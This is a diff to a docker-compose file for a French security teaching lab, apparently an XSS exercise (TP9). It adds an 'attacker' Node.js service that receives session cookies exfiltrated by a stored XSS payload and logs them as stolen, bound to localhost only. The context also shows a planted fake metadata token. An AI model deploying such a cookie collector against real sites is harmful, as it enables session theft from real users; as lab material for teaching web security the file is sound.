@@ -29,3 +29,24 @@ services:
     command: ["-text=SECRET-INTERNAL-TOKEN=aws-fake-metadata-9f3b2c"]
     expose:
       - "5678"   # accessible seulement depuis le réseau docker, pas publié
+
+  # Collecteur « attaquant » (TP9 - XSS) : reçoit les cookies exfiltrés par le
+  # payload XSS stocké et les affiche dans ses logs. Lié à 127.0.0.1 uniquement
+  # (poste de l'étudiant qui joue l'attaquant) — jamais exposé au réseau.
+  # PID 1 = serveur node sans sous-process -> pas de `init:` nécessaire ici.
+  # Image épinglée (reproductibilité).
+  collector:
+    image: node:20.18.1
+    container_name: attacker-collector
+    command:
+      - node
+      - -e
+      - |
+        require('http').createServer((req, res) => {
+          const m = req.url.match(/[?&]c=([^&]*)/);
+          if (m) console.log(new Date().toISOString(), 'COOKIE VOLE:', decodeURIComponent(m[1]));
+          res.writeHead(200, { 'Access-Control-Allow-Origin': '*' });
+          res.end('ok');
+        }).listen(8081, () => console.log('Collecteur attaquant en ecoute sur :8081 — lire avec: docker compose logs -f collector'));
+    ports:
+      - "127.0.0.1:8081:8081"   # attaquant local seulement
